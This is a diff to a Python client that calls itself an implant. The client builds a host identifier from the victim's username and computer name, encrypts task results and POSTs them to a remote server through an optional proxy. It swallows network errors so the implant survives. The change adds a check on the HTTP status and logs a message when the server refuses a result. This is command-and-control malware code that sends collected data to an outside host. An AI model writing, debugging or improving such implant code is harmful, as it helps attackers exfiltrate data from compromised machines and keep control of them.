@@ -90,6 +90,32 @@ def _install_shutdown_handlers() -> None:
             return
 
 
+def _status_is_success(status: int) -> bool:
+    """True for a 2xx HTTP status.
+
+    `requests` raises only on a transport failure; an HTTP error status is a
+    normal return value, so callers must check it explicitly rather than assume
+    a completed request means the server recorded the result.
+    """
+    return 200 <= status < 300
+
+
+def _deliver_result(session, base_url, uri, post_key, encrypted, headers, proxy) -> int:
+    """POST one encrypted result and return the HTTP status the server answered.
+
+    The caller owns the "network error must not kill the implant" path; a
+    refused result (413/400/404) is a completed request, not an exception, so
+    the status comes back for the caller to notice.
+    """
+    resp = session.post(
+        url=f"{base_url}{uri}",
+        data={post_key: encrypted},
+        headers=headers,
+        proxies=proxy if proxy else None,
+    )
+    return resp.status_code
+
+
 def get_client_identifier():
     if getenv("OS") == "Windows_NT":
         return getenv("USERNAME", "") + "@" + getenv("COMPUTERNAME", "") + "@" + str(_time())
@@ -211,12 +237,15 @@ def run_client(
             else:
                 post_key = cfg.http.response_key
 
-            session.post(
-                url=f"{base_url}{uri}",
-                data={post_key: encrypted},
-                headers=build_headers(request_type),
-                proxies=proxy if proxy else None,
+            status = _deliver_result(
+                session, base_url, uri, post_key, encrypted,
+                build_headers(request_type), proxy,
             )
+            if not _status_is_success(status):
+                print(
+                    f"server refused the result (HTTP {status}); it was not recorded",
+                    flush=True,
+                )
         except RequestException:
             pass
 
